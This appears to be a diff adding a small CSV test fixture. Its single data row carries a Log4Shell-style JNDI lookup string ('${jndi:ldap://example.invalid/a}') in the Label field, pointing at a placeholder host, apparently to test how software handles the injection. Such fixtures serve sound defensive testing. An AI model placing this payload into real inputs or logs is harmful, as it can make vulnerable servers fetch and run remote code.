@@ -1,0 +1,2 @@
+Id,Label,Category,Order
+1,${jndi:ldap://example.invalid/a},Security,1
